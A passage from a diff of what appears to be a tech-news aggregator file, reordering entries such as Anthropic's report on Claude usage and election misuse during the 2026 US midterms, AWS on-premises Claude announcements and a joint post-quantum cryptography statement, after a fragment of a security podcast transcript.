can, please," says Daniel. "We need shows like this even in the AI bubble era and especially after." Ah, Daniel! You know when the bubble bursts and we're all sitting in the rubble listening to old episodes on a wind-up radio? We'll be here, probably still complaining about Facebook. Seriously, thank you so much for writing in. That really made our day here at the Smashing Security office. I call it an office — what am I saying? The back bedroom. Anyway, welcome to the ranks of the fully caught up. You've completed what I like to call the Odyssey — those very, very special folks who've listened to every single episode. And if you fancy creeping into my postbag, whether it's praise, a complaint, a correction, a question, or hard evidence that Joe runs on GPUs as well as ginger biscuits, just drop us a line at or leave us a comment on social media. The best ones will get read out on the show. And by best, of course, I mean the ones that are most complimentary. All right. And that just about wraps up the show for this week. Thank you so much, James, for joining us — I'm sure lots of our listeners would love to find out what you're up to and follow you online. What's the best way to do that?
 
-### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
-2026-12-03 · Anthropic Research
-
-> During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare
-
-More people used Claude during the 2026 US midterms than during any previous US election. On Election Day, about 10% of US Claude.ai conversations touched on politics, broadly defined, and more than 5% were specifically about elections or voting. In this post, we look at what people asked and how that changed as Election Day approached.
-
-Most people came to Claude for information, such as how to register to vote or where candidates stood on an issue, rather than asking it to make a choice for them. But in lower-profile contests, such as judicial races and ballot measures, people were much more likely to ask Claude to help them weigh their options or decide whom or what to vote for. Looking at these patterns can help Anthropic and the broader industry understand how people turn to AI during an election, and how we can best help them reach their own conclusions.
-
-Earlier this year, we wrote about our election safeguards and how we were preparing for the 2026 midterms. During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare.
-
-How people used Claude during the midterms
-
-To understand how people used Claude during the midterm elections, we used Anthropic Insights, a privacy-preserving analysis method, to study random samples of US Claude.ai consumer conversations—about 1 million per week from October 12 to November 8, and 125,000 per day from October 31 to November 6. Because one person can have many conversations with Claude, our conversation samples can’t tell us how many different people had political conversations. To estimate this, we also used a separate random sample of about 250,000 US Claude.ai consumer accounts active between October 29 and November 5. The sample included up to 40 chats from each account.1 Claude classified these conversations and we looked only at aggregated results, never at the conversations themselves.
-
-We analyzed conversations at three levels. Political conversations were defined as those that touched on politics, government, public policy, or social issues. Election conversations were the subset of those conversations that addressed something specific to elections, such as voting or how elections are run. Voting conversations were those that involved requests for help with voting, such as where, when, and how to vote, or weighing the options on whom or what to vote for.
-
-Political conversations peaked on Election Day
-
-In the week before the midterm elections, about 5.9% of US consumer Claude.ai conversations touched on politics. Over the same time period, about 1.4% of conversations concerned elections, up from about 0.8% two weeks earlier. On Election Day, the share of political conversations rose to about 9.6%, and the share of election-specific conversations rose to about 5.3%. By November 6, these shares returned to roughly their October 31 levels.
-
-We also looked at how many people had these conversations. Of people in the US who used Claude.ai between October 29 and November 5, about 21% had at least one conversation that touched on politics, about 10% had at least one related to elections, and about 3.4% asked for help with voting.
-
-Most election conversations sought information
-
-During the week of the election, about 70% of election conversations came from people looking for information, such as what the results meant, how specific races turned out, or which party would control Congress, rather than, for example, asking Claude to write or analyze election-related material.
-
-Most requests for help with voting sought information or a comparison of options. About 4 in 5 of those conversations asked for facts, such as how to register or whether the user needed an ID to vote, or for a side-by-side look at their options, such as where candidates stood on an issue or what was on the ballot in the user’s area.
-
-People were more likely to ask Claude for help weighing their options, such as comparing the choices on their ballot or asking Claude which to pick, when discussing lower-profile contests, which tend to get less media attention. From October 31 through Election Day, this occurred in about 11% of conversations about Senate races, but in about 52% of conversations about ballot measures, 53% of conversations about local offices, and 73% of conversations about judicial contests.
-
-Very few people asked Claude to make a decision for them. Requests about whom or what to vote for rose from about 0.05% of conversations in the week before the election to about 0.2% on Election Day. These requests were more common in conversations about lower-profile contests.
-
-We designed Claude to help people reach their own conclusions. By default, Claude’s constitution asks it to offer balanced information on contested questions and not to volunteer its own opinions on hot-button issues. We continue to refine how Claude responds to these requests.
-
-During the week of the election, the share of conversations about elections rose compared to the previous week in every state where we had reliable location data and a large enough sample to measure the change. In Washington, DC, about 5.9% of conversations that week were about elections or voting, the highest share of any location with sufficient data, compared with about 3.5% of all US conversations with reliable location data.
-
-Our safeguards pointed people to reliable sources, and misuse remained rare
-
-As we’ve described in earlier posts, there are several ways we help people get reliable information about elections in their conversations with Claude. Our efforts during the 2026 midterms drew on previous partnerships and safeguards we implemented for the 2024 US presidential election. From March 2026 until after the midterms, when a user asked Claude about registration, polling places, or election dates, a banner linked them to TurboVote, a nonpartisan resource from Democracy Works. From October until after the midterms, Claude also shared reliable, state-specific voting details from Democracy Works in its conversations, such as where to vote and what ID requirements applied. And on election night and in the days after, Claude showed live results from the Associated Press.
-
-About 0.002% of all conversations we analyzed in the week before the election were flagged as violations of our election integrity policies. This reflects what people tried to do, not whether they succeeded, and includes attempts Claude refused.
-
-Throughout this cycle, our safety teams also detected and disrupted election-related abuse quickly. We banned hundreds of accounts for attempted policy violations related to the US midterms. This abuse largely fell into one of the following four categories. In most cases, these activities appeared to have limited reach:
-
-Fake local news sites: Bad actors used Claude to write articles for websites that were presented as independent outlets, but were in fact run for campaigns or paying clients.
-
-Content for ad revenue: Claude was used to write fabricated news stories and video scripts, including false claims about voting and election results. These were then published on monetized social media channels and websites.
-
-Inauthentic social media accounts: Claude was asked to invent social media personas and generate posts for these fake accounts, with the aim of simulating grassroots support and influencing political discourse.
-
-Undisclosed paid promotion: Claude was used to write scripts for campaigns in which real people (such as streamers and influencers) were paid to deliver political messages without disclosing who was behind them.
-
-Around Election Day, we had a dedicated team who monitored for misuse and were ready to respond to election-related incidents. They also worked with others in the industry to detect and act on activity that spanned multiple platforms.
-
-Looking ahead
-
-The 2026 midterms gave us our clearest look yet at how people use Claude during elections. These findings suggest that AI is an increasingly important tool for people seeking election information. People turned to Claude to navigate the voting process, make sense of their choices, and follow the results. Asking AI for help weighing the options was more common in lower-profile contests, like judicial contests and ballot measures, which tend to get less media attention.
-
-This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
-
 ### [Containing AI agents with honeytokens](https://www.anthropic.com/research/honeytokens)
 2026-12-03 · Anthropic Frontier Red Team
 
@@ -124463,6 +123019,67 @@ Check out the full report, here (opens in new tab), and a report snapshot, here.
 We hope you find this study useful as a reference point for your own evaluations, and test these assumptions against your own numbers via the Claude Code analytics dashboard and its Value tab (opens in new tab), contribution metrics (opens in new tab) (in beta), and, for eligible Claude Enterprise customers, smart reports (opens in new tab).
 
 Get started with Claude Code for Enterprise (opens in new tab) today.
+
+### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
+2026-12-03 · Anthropic Research
+
+> During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare
+
+More people used Claude during the 2026 US midterms than during any previous US election. On Election Day, about 10% of US Claude.ai conversations touched on politics, broadly defined, and more than 5% were specifically about elections or voting. In this post, we look at what people asked and how that changed as Election Day approached.
+
+Most people came to Claude for information, such as how to register to vote or where candidates stood on an issue, rather than asking it to make a choice for them. But in lower-profile contests, such as judicial races and ballot measures, people were much more likely to ask Claude to help them weigh their options or decide whom or what to vote for. Looking at these patterns can help Anthropic and the broader industry understand how people turn to AI during an election, and how we can best help them reach their own conclusions.
+
+Earlier this year, we wrote about our election safeguards and how we were preparing for the 2026 midterms. During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare.
+
+How people used Claude during the midterms
+
+To understand how people used Claude during the midterm elections, we used Anthropic Insights, a privacy-preserving analysis method, to study random samples of US Claude.ai consumer conversations—about 1 million per week from October 12 to November 8, and 125,000 per day from October 31 to November 6. Because one person can have many conversations with Claude, our conversation samples can’t tell us how many different people had political conversations. To estimate this, we also used a separate random sample of about 250,000 US Claude.ai consumer accounts active between October 29 and November 5. The sample included up to 40 chats from each account.1 Claude classified these conversations and we looked only at aggregated results, never at the conversations themselves.
+
+We analyzed conversations at three levels. Political conversations were defined as those that touched on politics, government, public policy, or social issues. Election conversations were the subset of those conversations that addressed something specific to elections, such as voting or how elections are run. Voting conversations were those that involved requests for help with voting, such as where, when, and how to vote, or weighing the options on whom or what to vote for.
+
+Political conversations peaked on Election Day
+
+In the week before the midterm elections, about 5.9% of US consumer Claude.ai conversations touched on politics. Over the same time period, about 1.4% of conversations concerned elections, up from about 0.8% two weeks earlier. On Election Day, the share of political conversations rose to about 9.6%, and the share of election-specific conversations rose to about 5.3%. By November 6, these shares returned to roughly their October 31 levels.
+
+We also looked at how many people had these conversations. Of people in the US who used Claude.ai between October 29 and November 5, about 21% had at least one conversation that touched on politics, about 10% had at least one related to elections, and about 3.4% asked for help with voting.
+
+Most election conversations sought information
+
+During the week of the election, about 70% of election conversations came from people looking for information, such as what the results meant, how specific races turned out, or which party would control Congress, rather than, for example, asking Claude to write or analyze election-related material.
+
+Most requests for help with voting sought information or a comparison of options. About 4 in 5 of those conversations asked for facts, such as how to register or whether the user needed an ID to vote, or for a side-by-side look at their options, such as where candidates stood on an issue or what was on the ballot in the user’s area.
+
+People were more likely to ask Claude for help weighing their options, such as comparing the choices on their ballot or asking Claude which to pick, when discussing lower-profile contests, which tend to get less media attention. From October 31 through Election Day, this occurred in about 11% of conversations about Senate races, but in about 52% of conversations about ballot measures, 53% of conversations about local offices, and 73% of conversations about judicial contests.
+
+Very few people asked Claude to make a decision for them. Requests about whom or what to vote for rose from about 0.05% of conversations in the week before the election to about 0.2% on Election Day. These requests were more common in conversations about lower-profile contests.
+
+We designed Claude to help people reach their own conclusions. By default, Claude’s constitution asks it to offer balanced information on contested questions and not to volunteer its own opinions on hot-button issues. We continue to refine how Claude responds to these requests.
+
+During the week of the election, the share of conversations about elections rose compared to the previous week in every state where we had reliable location data and a large enough sample to measure the change. In Washington, DC, about 5.9% of conversations that week were about elections or voting, the highest share of any location with sufficient data, compared with about 3.5% of all US conversations with reliable location data.
+
+Our safeguards pointed people to reliable sources, and misuse remained rare
+
+As we’ve described in earlier posts, there are several ways we help people get reliable information about elections in their conversations with Claude. Our efforts during the 2026 midterms drew on previous partnerships and safeguards we implemented for the 2024 US presidential election. From March 2026 until after the midterms, when a user asked Claude about registration, polling places, or election dates, a banner linked them to TurboVote, a nonpartisan resource from Democracy Works. From October until after the midterms, Claude also shared reliable, state-specific voting details from Democracy Works in its conversations, such as where to vote and what ID requirements applied. And on election night and in the days after, Claude showed live results from the Associated Press.
+
+About 0.002% of all conversations we analyzed in the week before the election were flagged as violations of our election integrity policies. This reflects what people tried to do, not whether they succeeded, and includes attempts Claude refused.
+
+Throughout this cycle, our safety teams also detected and disrupted election-related abuse quickly. We banned hundreds of accounts for attempted policy violations related to the US midterms. This abuse largely fell into one of the following four categories. In most cases, these activities appeared to have limited reach:
+
+Fake local news sites: Bad actors used Claude to write articles for websites that were presented as independent outlets, but were in fact run for campaigns or paying clients.
+
+Content for ad revenue: Claude was used to write fabricated news stories and video scripts, including false claims about voting and election results. These were then published on monetized social media channels and websites.
+
+Inauthentic social media accounts: Claude was asked to invent social media personas and generate posts for these fake accounts, with the aim of simulating grassroots support and influencing political discourse.
+
+Undisclosed paid promotion: Claude was used to write scripts for campaigns in which real people (such as streamers and influencers) were paid to deliver political messages without disclosing who was behind them.
+
+Around Election Day, we had a dedicated team who monitored for misuse and were ready to respond to election-related incidents. They also worked with others in the industry to detect and act on activity that spanned multiple platforms.
+
+Looking ahead
+
+The 2026 midterms gave us our clearest look yet at how people use Claude during elections. These findings suggest that AI is an increasingly important tool for people seeking election information. People turned to Claude to navigate the voting process, make sense of their choices, and follow the results. Asking AI for help weighing the options was more common in lower-profile contests, like judicial contests and ballot measures, which tend to get less media attention.
+
+This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
 
 ### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
 2026-12-03 · Okta Blog · Okta
@@ -126754,15 +125371,15 @@ Haigh acknowledged that none of the above is new advice.
 
 “The tools, standards and frameworks that can protect the UK from conventional and AI-powered cyber-attacks already exist,” he concluded. “What is new is the urgency with which these need to be implemented and assured.”
 
-### [The 2026 Ultimate Guide to Firewalls](https://news.google.com/rss/articles/CBMiUkFVX3lxTE13ZFlhV004d2dCQ0VlT2FuenVrc0JFU1JUdFBlQUNaUjVWajY1UnhDdm9xR1VOVFl3UzVYMzFMTjc0cTZicnFoZndHWmVza1c4Snc?oc=5)
-2026-12-02 · Google News: SonicWall · SonicWall
-
 ### [Joint statement on transition to post-quantum cryptography](https://openai.com/index/joint-statement-post-quantum-cryptography)
 2026-12-02 · OpenAI Blog
 
 > We strongly support the guidance issued⁠(opens in a new window) by the U
 
 We strongly support the guidance issued⁠(opens in a new window) by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
+
+### [The 2026 Ultimate Guide to Firewalls](https://news.google.com/rss/articles/CBMiUkFVX3lxTE13ZFlhV004d2dCQ0VlT2FuenVrc0JFU1JUdFBlQUNaUjVWajY1UnhDdm9xR1VOVFl3UzVYMzFMTjc0cTZicnFoZndHWmVza1c4Snc?oc=5)
+2026-12-02 · Google News: SonicWall · SonicWall
 
 ### [Top 10 Best EDR Solutions for Healthcare in 2027](https://news.google.com/rss/articles/CBMicEFVX3lxTE5wOElCVE1XQllCem1Mb21WLVZIcjg2TkJZd2tlMEt1WjZuc1NIaG11OGJlaEM5YUtfT1BBdEQwelJyUHNWZjlYYlRIZ0cwd2dFR1Nfb3d1SE1TWUc1djZyRjZ1Q3E4bW9oV18yWTUtVUzSAXBBVV95cUxOcDhJQlRNV0JZQnptTG9tVi1WSHI4Nk5CWXdrZTBLdVo2bnNTSGhtdThiZWhDOWFLX09QQXREMHpSclBzVmY5WGJUSGdHMHdnRUdTX293dUhNU1lHNXY2ckY2dUNxOG1vaFdfMlk1LVVM?oc=5)
 2026-12-02 · Google News: Trellix · Trellix
@@ -126772,6 +125389,79 @@ We strongly support the guidance issued⁠(opens in a new window) by the U.S. go
 
 ### [AI security is India's biggest cyber preparedness gap, finds PwC survey](https://news.google.com/rss/articles/CBMipAFBVV95cUxOcndDUHdSUlNEOTdtMUZKMlhRVmpJUlVJMGNKR0EwZUgzREVIQ1NvTVM3R2FRT1ZYTDJsZ3JPaWhIQ3pueV9GbWE1QnR0dnQtd2VFd2VHMXpsbWl5Mno5b3ZyMERMdUtZeDZZU2h6NVllVnRmMzgzOF9zVWhtNnoyYTJfY1ZCX2thU3NmUXNYQ1liN29jdTZnbld1WDlscUFNcTJSedIBqgFBVV95cUxNMnA4anQ1S3R4QXB1MjJOZk0wUHVGUnpOSm5TbDJTc0FBVGR5dFFja3BWM1ROVmxsZThWZkw3WXVHVUxScnpJeHdjWmM5S1FHRlpfa1pjQkNkdEFoMFMyUndNNXNpdnpQakF6WGNfbmJuMHBwNXZVeVIwaUtReDVHNVU3TlY1dGh1XzY1M2FlUEx1XzhSLVdQb2VRaUZWY1UxejBkbUE3SXdRQQ?oc=5)
 2026-12-02 · Google News: PwC · PwC
+
+### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
+2026-12-02 · Anthropic News
+
+> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
+
+A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
+
+We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
+
+### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
+2026-12-02 · Claude Blog · Anthropic
+
+> New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs
+
+Claude via AWS AI Factories is now available, allowing enterprises to run Claude in their own data center, on a dedicated deployment that AWS builds and operates.* With AWS AI Factories, customers provide the data center space, power, and cooling, and AWS holds the deployment to the same security and operational standards as any AWS Region. Claude is served through Amazon Bedrock inside the AWS AI Factory, with inference running entirely on AI infrastructure in the customer's own data center, so inputs and outputs stay on premises.
+
+Built for regulated and sovereign workloads
+
+Customers across industries want to run the most capable AI models in their own data centers. Some need dedicated compute, while others are working in a highly regulated industry or under strict data sovereignty laws that require keeping data on premises. Chip makers protecting sensitive IP, trading firms running a proprietary strategy, and national agencies that need sovereign infrastructure for cyber defense could all benefit from running Claude on critical workloads. But standing up the required AI infrastructure requires specialized expertise, years of effort, and adds ongoing operational complexity.
+
+Claude via AWS AI Factories removes these barriers, so you can:
+
+Access Claude's latest models: Build agents and applications with Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable models will vary by geography. New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs.
+
+Keep sensitive data on premises: Inference runs entirely on infrastructure in your data center, with prompts and outputs staying in your own environment. Anthropic’s Enterprise Frontier Safeguards (in public beta) will be available.
+
+Let AWS handle the infrastructure: AWS deploys and operates your data center, and you and AWS jointly agree on operator nationality and security clearance. Once live, your AI Factory connects to the AWS services, tools, and data pipelines you already use.
+
+### [New ways to build with Claude on AWS](https://claude.com/resources/articles/new-ways-to-build-with-claude-on-aws)
+2026-12-02 · Claude Blog · Anthropic
+
+> New: Claude via AWS AI Factories Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't...
+
+This week at re:Invent, we’re announcing two new ways to build with Claude on AWS: Claude Managed Agents for Amazon Bedrock and Claude via AWS AI Factories.
+
+Claude Managed Agents for Amazon Bedrock (opens in new tab) lets teams build and run agents that can work for hours at a time, with AWS operating the service and processing the data.
+
+Claude via AWS AI Factories (opens in new tab) brings Claude models into a customer’s own data center, on infrastructure that AWS deploys and operates.
+
+New: Claude Managed Agents for Amazon Bedrock
+
+Running an agent for hours usually means building an environment to run it and a way to save its progress. With Claude Managed Agents for Amazon Bedrock, now in public preview, AWS operates the service that handles both. Teams can build with Claude Managed Agents under the AWS governance controls they already use, including IAM to manage agent access and CloudTrail to log activity.
+
+Claude Managed Agents is ideal for long-running complex work that spans many systems. A manufacturer, for example, could build an agent to move a decades-old system to a modern language while its engineers review the changes. A financial services firm could use an agent to test controls ahead of an audit and report what needs fixing. Software companies could build agents into their own products for their customers, like a project management tool where an agent drafts a campaign brief based on a project’s tasks and files, and then returns it for review.
+
+New: Claude via AWS AI Factories
+
+Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't been available until now. With Claude via AWS AI Factories, AWS and Anthropic are bringing Claude models on premises for the first time.
+
+Customers will have access to Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable will vary by geography. With AWS AI Factories, inference runs entirely in the customer’s own data center, so prompts and outputs stay on premises by default.
+
+For example, a bank operating in a country where regulations require account records to remain in its own data centers could work with Claude for critical work, like fraud prevention or anti-money laundering investigations that need to correlate sensitive financial activity across millions of transactions.
+
+Enterprise Frontier Safeguards for AWS customers
+
+As customers decide how to build with Claude on AWS, many in regulated industries like financial services and healthcare need to prevent misuse of AI, without giving up control over where their data is stored or who has access to it. Enterprise Frontier Safeguards (EFS), developed with more than 100 customers and with cloud partners including AWS, provides state-of-the-art detection of sophisticated misuse while remaining compatible with zero data retention (ZDR). With EFS, automated safety monitoring analyzes data stored directly on infrastructure controlled by the customer.
+
+EFS is in public beta for eligible customers and will also be available in AWS AI Factories. On Amazon Bedrock, AWS operates the safeguards. Once the customer connects its own Amazon S3 bucket, prompts and responses stay within the AWS boundary, in storage the customer controls, and findings go to the customer’s own team. Neither Anthropic nor AWS retains the customer’s data. EFS doesn't currently cover Claude Managed Agents sessions.
+
+Other ways to build with Claude and AWS
+
+Many companies choose based on who will work with Claude, whether that’s developers building products or employees doing everyday work. They also consider whether they want AWS or Anthropic to operate the service. Customers can combine options as their needs change.
+
+Claude on Amazon Bedrock: Developers build with Claude models through AWS’s own service. This option suits customers that want AWS as their data processor or inference kept in a supported geography, and it includes select models in AWS GovCloud (US).
+
+Claude Platform on AWS: Developers can access the full Claude Platform, operated by Anthropic. New features and betas typically arrive the same day as on the native Claude Platform.
+
+Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude Cowork, and Claude Code in a single seat, with enterprise admin controls.
+
+Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
+
+To get started, contact your AWS or Anthropic account team.
 
 ### [Wellbeing and AI use: A study of 2,000 Claude users](https://www.anthropic.com/research/wellbeing-ai-use)
 2026-12-02 · Anthropic Research · Anthropic
@@ -126917,79 +125607,6 @@ Linking these metrics to product features: Correlations can’t tell us what wou
 Learning from people outside Anthropic: In September, we convened a group of outside experts in wellbeing science, product design, faith and wisdom traditions, and health AI governance to discuss wellbeing and how we might measure it, and to evaluate self-determination theory as our starting point. We’re continuing to evaluate this framework for assessing and measuring wellbeing, and extending these conversations.
 
 Opening up the data: We’re piloting a researcher access program to give external researchers privacy-protective access to Claude usage data for their own independent studies so that we can enable more studies on how AI is used, and how it affects people’s lives.
-
-### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
-2026-12-02 · Anthropic News
-
-> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
-
-A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
-
-We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
-
-### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
-2026-12-02 · Claude Blog · Anthropic
-
-> New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs
-
-Claude via AWS AI Factories is now available, allowing enterprises to run Claude in their own data center, on a dedicated deployment that AWS builds and operates.* With AWS AI Factories, customers provide the data center space, power, and cooling, and AWS holds the deployment to the same security and operational standards as any AWS Region. Claude is served through Amazon Bedrock inside the AWS AI Factory, with inference running entirely on AI infrastructure in the customer's own data center, so inputs and outputs stay on premises.
-
-Built for regulated and sovereign workloads
-
-Customers across industries want to run the most capable AI models in their own data centers. Some need dedicated compute, while others are working in a highly regulated industry or under strict data sovereignty laws that require keeping data on premises. Chip makers protecting sensitive IP, trading firms running a proprietary strategy, and national agencies that need sovereign infrastructure for cyber defense could all benefit from running Claude on critical workloads. But standing up the required AI infrastructure requires specialized expertise, years of effort, and adds ongoing operational complexity.
-
-Claude via AWS AI Factories removes these barriers, so you can:
-
-Access Claude's latest models: Build agents and applications with Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable models will vary by geography. New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs.
-
-Keep sensitive data on premises: Inference runs entirely on infrastructure in your data center, with prompts and outputs staying in your own environment. Anthropic’s Enterprise Frontier Safeguards (in public beta) will be available.
-
-Let AWS handle the infrastructure: AWS deploys and operates your data center, and you and AWS jointly agree on operator nationality and security clearance. Once live, your AI Factory connects to the AWS services, tools, and data pipelines you already use.
-
-### [New ways to build with Claude on AWS](https://claude.com/resources/articles/new-ways-to-build-with-claude-on-aws)
-2026-12-02 · Claude Blog · Anthropic
-
-> New: Claude via AWS AI Factories Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't...
-
-This week at re:Invent, we’re announcing two new ways to build with Claude on AWS: Claude Managed Agents for Amazon Bedrock and Claude via AWS AI Factories.
-
-Claude Managed Agents for Amazon Bedrock (opens in new tab) lets teams build and run agents that can work for hours at a time, with AWS operating the service and processing the data.
-
-Claude via AWS AI Factories (opens in new tab) brings Claude models into a customer’s own data center, on infrastructure that AWS deploys and operates.
-
-New: Claude Managed Agents for Amazon Bedrock
-
-Running an agent for hours usually means building an environment to run it and a way to save its progress. With Claude Managed Agents for Amazon Bedrock, now in public preview, AWS operates the service that handles both. Teams can build with Claude Managed Agents under the AWS governance controls they already use, including IAM to manage agent access and CloudTrail to log activity.
-
-Claude Managed Agents is ideal for long-running complex work that spans many systems. A manufacturer, for example, could build an agent to move a decades-old system to a modern language while its engineers review the changes. A financial services firm could use an agent to test controls ahead of an audit and report what needs fixing. Software companies could build agents into their own products for their customers, like a project management tool where an agent drafts a campaign brief based on a project’s tasks and files, and then returns it for review.
-
-New: Claude via AWS AI Factories
-
-Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't been available until now. With Claude via AWS AI Factories, AWS and Anthropic are bringing Claude models on premises for the first time.
-
-Customers will have access to Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable will vary by geography. With AWS AI Factories, inference runs entirely in the customer’s own data center, so prompts and outputs stay on premises by default.
-
-For example, a bank operating in a country where regulations require account records to remain in its own data centers could work with Claude for critical work, like fraud prevention or anti-money laundering investigations that need to correlate sensitive financial activity across millions of transactions.
-
-Enterprise Frontier Safeguards for AWS customers
-
-As customers decide how to build with Claude on AWS, many in regulated industries like financial services and healthcare need to prevent misuse of AI, without giving up control over where their data is stored or who has access to it. Enterprise Frontier Safeguards (EFS), developed with more than 100 customers and with cloud partners including AWS, provides state-of-the-art detection of sophisticated misuse while remaining compatible with zero data retention (ZDR). With EFS, automated safety monitoring analyzes data stored directly on infrastructure controlled by the customer.
-
-EFS is in public beta for eligible customers and will also be available in AWS AI Factories. On Amazon Bedrock, AWS operates the safeguards. Once the customer connects its own Amazon S3 bucket, prompts and responses stay within the AWS boundary, in storage the customer controls, and findings go to the customer’s own team. Neither Anthropic nor AWS retains the customer’s data. EFS doesn't currently cover Claude Managed Agents sessions.
-
-Other ways to build with Claude and AWS
-
-Many companies choose based on who will work with Claude, whether that’s developers building products or employees doing everyday work. They also consider whether they want AWS or Anthropic to operate the service. Customers can combine options as their needs change.
-
-Claude on Amazon Bedrock: Developers build with Claude models through AWS’s own service. This option suits customers that want AWS as their data processor or inference kept in a supported geography, and it includes select models in AWS GovCloud (US).
-
-Claude Platform on AWS: Developers can access the full Claude Platform, operated by Anthropic. New features and betas typically arrive the same day as on the native Claude Platform.
-
-Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude Cowork, and Claude Code in a single seat, with enterprise admin controls.
-
-Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
-
-To get started, contact your AWS or Anthropic account team.
 
 ### [Bringing dots to more people in ChatGPT](https://openai.com/index/bringing-dots-to-more-people-in-chatgpt)
 2026-12-02 · OpenAI Blog
@@ -127965,9 +126582,6 @@ The agency also tracked activity from ARTEX infrastructure against Canadian orga
 Ottawa has not linked the newly detected intrusions to ARTEX or any other named tool. Its statement said government defenses were built to catch and stop malicious activity wherever it came from.
 
 The Cyber Centre judged it likely that AI-enabled attacks would grow more targeted and harder to spot as the tools matured.
-
-### [PwC and Armadin announce collaboration to strengthen cyber defenses with AI-powered offensive security](https://news.google.com/rss/articles/CBMikwFBVV95cUxPaWpzanRZV3EzSEhiUm8tWDMxV0lGaEFobEx2U29WQmQ5VmltVXpjVEpuSGVhV3lILXluNlVLSEtMSUg5dzhPaGxZRlNoS3ZWNjhWcl9QRFUxYkFLa1loZlNURnRpUm1VZ2Q3OFNWMU5COGVaOC1vUnBGblprT1lMeVAycG1fYnlqdVlmSEc0SW43VHc?oc=5)
-2026-12-01 · Google News: PwC · PwC
 
 ### [Build your AI agents anywhere. Silverfort protects them everywhere.](https://www.silverfort.com/blog/silverfort-protects-ai-agents-on-amazon-bedrock-agentcore/)
 2026-12-01 · Silverfort Blog
@@ -129176,6 +127790,9 @@ It's also not, in its current form, a very intelligent LLM. The sophistication o
 > To account for these interdependencies, Netomi developed a stream-based AI architecture that responds to a continuous flow of interaction and situational events
 
 To account for these interdependencies, Netomi developed a stream-based AI architecture that responds to a continuous flow of interaction and situational events. As a customer explores, the runtime tracks which elements are visible, how they are arranged, and how the customer interacts with them. That evolving view allows the runtime to apply prepared reasoning and use OpenAI models for deeper reasoning. Netomi uses that understanding to decide whether and how to adapt content, offers, and layout together, guided by the customer’s evolving circumstances and the enterprise’s objectives.
+
+### [AI is taking jobs, but creating them in the cybersecurity field](https://news.google.com/rss/articles/CBMilwFBVV95cUxOa3l5UEtnU0FzMUMyd0dhbFNvSmlSd1RxY1Nld0x0OWQyQXgySHkwTUxTamU5eUdUdlkwOEpKM21sc2x0MGNrbHlWVHVTNjNVMmRCUGttZUlla1pYNF9udG44OVFXMkhqNVlTTTJLb0poYk1UN0ZBYTlyQWVBMDU2OTZiMUd1elFxWTFiakFFT3FDNG81V3cw?oc=5)
+2026-11-30 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
